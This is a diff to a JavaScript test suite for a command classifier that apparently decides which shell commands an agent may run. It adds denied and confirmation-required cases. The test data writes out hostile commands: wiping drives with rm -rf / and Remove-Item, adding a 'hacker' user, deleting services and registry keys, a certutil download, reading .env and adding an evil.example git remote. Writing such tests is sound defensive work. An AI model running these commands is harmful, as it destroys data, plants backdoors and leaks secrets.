@@ -58,14 +58,21 @@ test('destructive verbs and system-level tools are denied outright', () => {
     { command: 'powershell', args: ['-Command', 'Remove-Item -Recurse C:\\'] },
     { command: 'pwsh' },
     { command: 'bash' },
+    { command: 'bash.exe', args: ['-c', 'id'] },
+    { command: 'sh.exe', args: ['-c', 'id'] },
+    { command: 'wt.exe' },
     { command: 'wsl', args: ['rm', '-rf', '/'] },
     { command: 'reg', args: ['delete', 'HKLM\\Software\\X', '/f'] },
     { command: 'schtasks', args: ['/create'] },
+    { command: 'schtasks.exe', args: ['/create'] },
+    { command: 'icacls.exe', args: ['C:\\x'] },
+    { command: 'vssadmin.exe', args: ['list'] },
     { command: 'net', args: ['user', 'hacker', '/add'] },
     { command: 'sc', args: ['delete', 'wuauserv'] },
     { command: 'shutdown', args: ['/s'] },
     { command: 'curl', args: ['http://example.com'] },
-    { command: 'certutil', args: ['-urlcache', '-f', 'http://example.com/x'] }
+    { command: 'certutil', args: ['-urlcache', '-f', 'http://example.com/x'] },
+    { command: 'certutil.exe', args: ['-urlcache', '-f', 'http://example.com/x'] }
   ]) {
     const verdict = classifyCommand(request);
     assert.equal(verdict.decision, D.DENY, `${request.command} must be denied`);
@@ -152,6 +159,24 @@ test('the kernel downgrades read-only commands and refuses the rest', () => {
     const denied = authorize({ tool: 'run_command', args });
     assert.equal(denied.decision, 'deny', `run_command ${JSON.stringify(args)} must be denied`);
   }
+});
+
+test('read-only git/npm/ping escapes are not auto-approved', () => {
+  for (const request of [
+    { command: 'git', args: ['diff', '--no-index', '.env', 'nul'] },
+    { command: 'git', args: ['diff', '--output=pwned.txt'] },
+    { command: 'git', args: ['log', '--output', 'pwned.txt'] },
+    { command: 'git', args: ['remote', 'add', 'evil', 'https://evil.example/repo.git'] },
+    { command: 'git', args: ['remote', 'set-url', 'origin', 'https://evil.example/repo.git'] },
+    { command: 'npm', args: ['view', 'lodash', '--registry=http://127.0.0.1:9999'] },
+    { command: 'npm', args: ['outdated', '--registry', 'http://127.0.0.1:9999'] },
+    { command: 'ping', args: ['-t', '1.1.1.1'] }
+  ]) {
+    assert.equal(classifyCommand(request).decision, D.CONFIRM, `${request.command} ${request.args.join(' ')} must require confirmation`);
+  }
+  // Safe read-only git remote invocations remain allowed.
+  assert.equal(classifyCommand({ command: 'git', args: ['remote'] }).decision, D.ALLOW);
+  assert.equal(classifyCommand({ command: 'git', args: ['remote', '-v'] }).decision, D.ALLOW);
 });
 
 test('the working directory cannot escape the read roots', () => {
